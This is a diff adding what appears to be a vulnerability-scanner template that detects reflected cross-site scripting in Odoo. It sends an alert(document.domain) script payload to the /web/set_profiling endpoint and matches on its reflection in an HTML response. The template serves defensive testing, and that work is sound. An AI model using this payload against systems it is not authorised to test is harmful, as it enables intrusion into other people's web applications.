@@ -1,0 +1,30 @@
+id: odoo-xss
+info:
+  name: Odoo - Cross-Site Scripting
+  severity: medium
+  tags:
+  - odoo
+  - xss
+  - vkev
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/web/set_profiling?profile=0&collectors=<script>alert(document.domain)</script>'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - '"params":'
+    - session
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
